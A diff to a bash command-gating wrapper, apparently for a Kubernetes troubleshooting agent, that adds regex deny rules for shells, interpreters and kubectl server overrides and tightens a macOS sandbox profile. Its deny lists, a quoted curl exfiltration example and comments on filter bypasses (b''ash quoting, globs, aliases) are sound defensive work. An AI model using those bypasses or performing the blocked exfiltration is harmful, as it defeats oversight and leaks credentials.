@@ -178,6 +178,29 @@ if echo "$CMD" | grep -E '(>>?|<\()' >/dev/null; then
   _deny "$CMD"
 fi
 
+# A first filter with clear refusals, not the boundary: quoting (b''ash), globs and aliases get past
+# any text check, and the OS sandbox below contains them. Matched in command position only. A newline
+# is a command separator; a backslash-newline is a continuation.
+_ask_cp_text="$(printf '%s\n' "$CMD" | awk '{ if (sub(/\\$/, "")) printf "%s ", $0; else printf "%s;", $0 }')"
+_ask_cp_start='(^-(c|lc|cl|l[[:space:]]+-c)([[:space:]]+-l)?[[:space:]]+|[;&|(){!][[:space:]]*|(^|[[:space:];&|(){])(then|do|else|elif|if|while|until|time|coproc)[[:space:]]+(-p[[:space:]]+)?)'
+_ask_cp_vars='([A-Za-z_][A-Za-z0-9_]*=("[^"]*"|'"'"'[^'"'"']*'"'"'|[^[:space:];&|]*)[[:space:]]+)*'
+_ask_cp_name='([^[:space:];&|(){}<>]*/)?(bash|sh|zsh|ksh|dash|csh|tcsh|fish|source|enable|alias|shopt|docker|podman|nerdctl|orb|orbctl|limactl|colima|launchctl)([[:space:];&|)}<>]|$)'
+_ask_cp_dot='\.[[:space:]]+[^[:space:];&|()=<>}]'
+_ask_cp_redirect='[0-9]*<'
+if [[ "$_ask_cp_text" =~ ${_ask_cp_start}${_ask_cp_vars}${_ask_cp_name} ||
+      "$_ask_cp_text" =~ ${_ask_cp_start}${_ask_cp_vars}${_ask_cp_dot} ||
+      "$_ask_cp_text" =~ ${_ask_cp_start}${_ask_cp_redirect} ]]; then
+  _deny "$CMD"
+fi
+
+# kubectl pointed at another server or kubeconfig would send the /ask credential there.
+_ask_kube_text="$(printf '%s\n' "$_KUBECTL_SCAN" | awk '{ if (sub(/\\$/, "")) printf "%s ", $0; else printf "%s;", $0 }')"
+_ask_kube_override='(^|[^[:alnum:]_-])kubectl([^[:alnum:]_-][^;|&]*)?[[:space:]"'"'"'](--server|--kubeconfig)([=[:space:]"'"'"']|$)'
+_ask_kube_short='(^|[^[:alnum:]_-])kubectl([^[:alnum:]_-][^;|&]*)?[[:space:]"'"'"']-s'
+if [[ "$_ask_kube_text" =~ $_ask_kube_override || "$_ask_kube_text" =~ $_ask_kube_short ]]; then
+  _deny "$CMD"
+fi
+
 # Outbound network clients — the sandbox does not need general egress to troubleshoot
 # (kubectl talks to the API server directly). Block them outright so a readable-file
 # exfil (curl "https://x/?d=$(...)") has nowhere to send the data.
@@ -263,7 +286,7 @@ for _p in "${K3DM_REPO}" "${SHOPPING_CARTS_ROOT}" /tmp /var/tmp /proc /sys "${_D
   fi
 done
 
-_scope_text="$(printf '%s' "$CMD" | sed "s/[;|&()<>\"'=]/ /g")"
+_scope_text="$(printf '%s' "$CMD" | tr '\n\r' '  ' | sed "s/[;|&()<>\"'=]/ /g")"
 read -r -a _tokens <<< "$_scope_text"
 for _token in "${_tokens[@]}"; do
   if [[ "$_token" == ~* ]]; then
@@ -356,20 +379,80 @@ fi
 
 _record_command "$CMD" allowed
 
+_ask_net=""
+_ask_server_key_re='^[[:space:]]*server:'
+_ask_server_re='^[[:space:]]*server:[[:space:]]*https://(127\.0\.0\.1|localhost):([0-9]{1,5})/?[[:space:]]*$'
+if [[ -f "$_ASK_KUBECONFIG_FILE" && -r "$_ASK_KUBECONFIG_FILE" ]]; then
+  while IFS= read -r _ask_line || [[ -n "$_ask_line" ]]; do
+    if [[ "$_ask_line" =~ $_ask_server_key_re ]]; then
+      if [[ "$_ask_line" =~ $_ask_server_re ]] && (( 10#${BASH_REMATCH[2]} >= 1 && 10#${BASH_REMATCH[2]} <= 65535 )); then
+        _ask_net="(allow network-outbound (remote tcp \"localhost:$((10#${BASH_REMATCH[2]}))\"))"
+      fi
+      break
+    fi
+  done < "$_ASK_KUBECONFIG_FILE"
+fi
+
+_ask_meta=""
+for _ask_dir in "$_REPO_CANON" "$_SHOPPING_CANON" "$_LOCAL_DATA" "$_ASK_KUBECONFIG_FILE"; do
+  while [[ "$_ask_dir" == /?* ]]; do
+    _ask_dir="${_ask_dir%/*}"
+    _ask_meta="$_ask_meta (literal \"${_ask_dir:-/}\")"
+  done
+done
+_ask_exec=""
+_ask_path_rest="${PATH-}:"
+while [[ -n "$_ask_path_rest" ]]; do
+  _ask_dir="${_ask_path_rest%%:*}"
+  _ask_path_rest="${_ask_path_rest#*:}"
+  [[ "$_ask_dir" == /* && -d "$_ask_dir" ]] || continue
+  _ask_dir="$(_canon "$_ask_dir" && printf '\034')" || continue
+  _ask_dir="${_ask_dir%$'\034'}"
+  _ask_dir="${_ask_dir%$'\n'}"
+  [[ "$_ask_dir" != / && "$_ask_dir" != "$_HOME_CANON" && "$_ask_dir" != *[\"\\]* && "$_ask_dir" != *$'\n'* ]] || continue
+  _ask_exec="$_ask_exec (subpath \"$_ask_dir\")"
+done
+
 _profile="(version 1)
-(allow default)
+(deny default)
+(import \"system.sb\")
+(allow process-fork)
+(allow process-exec (subpath \"/bin\") (subpath \"/sbin\") (subpath \"/usr/bin\") (subpath \"/usr/sbin\") (subpath \"/usr/libexec\")
+                    (subpath \"/opt/homebrew\") (subpath \"/usr/local\") (subpath \"/Library/Developer/CommandLineTools\")
+                    (subpath \"/Applications/Xcode.app/Contents/Developer\") (subpath \"$_REPO_CANON\") (subpath \"$_SHOPPING_CANON\")${_ask_exec})
+(allow file-read*)
 (deny file-read* file-write* (subpath \"$_HOME_CANON\"))
 (allow file-read* (subpath \"$_REPO_CANON\") (subpath \"$_SHOPPING_CANON\")
                   (subpath \"$_LOCAL_DATA\") (literal \"$_ASK_KUBECONFIG_FILE\")
                   (subpath \"$_HELM\")
                   (subpath \"$_HELM_PREFS\") (subpath \"$_HELM_CACHE\")
                   (literal \"$_GITCONFIG\") (subpath \"$_GIT_CONFIG\"))
-(allow file-write* (subpath \"$_ASK_KUBE_CACHE\") (subpath \"$_HELM_CACHE\"))
-(deny process-exec (regex #\"/(python[0-9.]*|Python|perl[0-9.]*|ruby[0-9.]*|node|deno|bun|osascript|php[0-9.]*|lua[0-9.]*|tclsh[0-9.]*|Rscript|gdb|lldb)\$\"))"
+(allow file-read-metadata${_ask_meta})
+(allow file-write* (subpath \"$_ASK_KUBE_CACHE\")
+                   (literal \"/private/tmp\") (regex #\"^/private/tmp/sh-thd-[0-9]+\$\") (regex #\"^/private/tmp/diff\\.[A-Za-z0-9]+\$\")
+                   (literal \"/dev/null\") (literal \"/dev/tty\") (literal \"/dev/dtracehelper\") (regex #\"^/dev/fd/\"))
+(deny file-write-unlink file-write-mode (literal \"$_ASK_KUBE_CACHE\"))
+(deny file-write-flags file-write-acl)
+(allow file-ioctl (literal \"/dev/null\") (literal \"/dev/tty\") (regex #\"^/dev/fd/\"))
+(allow signal (target same-sandbox))
+(deny mach-lookup (global-name \"com.apple.trustd\") (global-name \"com.apple.trustd.agent\"))
+(deny mach-lookup (xpc-service-name-prefix \"\"))
+(deny process-info*)
+(allow process-info* (target same-sandbox))
+(deny process-exec (regex #\"/(python[0-9.]*|Python|perl[0-9.]*|ruby[0-9.]*|node|deno|bun|osascript|osacompile|php[0-9.]*|lua[-0-9.]*|luajit[-0-9.]*|tclsh[0-9.]*|wish[0-9.]*|expect|Rscript|gdb|lldb|swift|swiftc|swift-frontend|nvim|pwsh|dotnet|rpmlua|k6)\$\")
+                   (literal \"/bin/launchctl\") (literal \"/usr/bin/open\") (literal \"/usr/bin/pbcopy\") (literal \"/usr/bin/pbpaste\")
+                   (literal \"/usr/bin/defaults\") (literal \"/usr/bin/security\") (literal \"/usr/bin/shortcuts\")
+                   (subpath \"$_ASK_KUBE_CACHE\") (regex #\"^/private/tmp/(sh-thd-[0-9]+|diff\\.[A-Za-z0-9]+)\$\"))
+(deny file-map-executable (subpath \"$_ASK_KUBE_CACHE\") (regex #\"^/private/tmp/(sh-thd-[0-9]+|diff\\.[A-Za-z0-9]+)\$\"))
+${_ask_net}"
 
 _ask_restore_locale
+_ask_env=("HOME=$HOME" "PATH=${PATH-}" "KUBECONFIG=$KUBECONFIG" "KUBECACHEDIR=$KUBECACHEDIR" "GIT_CONFIG_GLOBAL=/dev/null")
+for _ask_var in USER LOGNAME SHELL TMPDIR LANG LC_ALL LC_CTYPE LC_MESSAGES LC_COLLATE LC_NUMERIC LC_TIME TERM TZ __CF_USER_TEXT_ENCODING; do
+  if [[ -n "${!_ask_var+set}" ]]; then _ask_env+=("$_ask_var=${!_ask_var}"); fi
+done
 if [[ "$_ask_os_sandbox" == 1 ]]; then
-  exec /usr/bin/sandbox-exec -p "$_profile" /bin/bash "$@"
+  exec /usr/bin/env -i "${_ask_env[@]}" /usr/bin/sandbox-exec -p "$_profile" /bin/bash "$@"
 fi
 
-exec /bin/bash "$@"
+exec /usr/bin/env -i "${_ask_env[@]}" /bin/bash "$@"
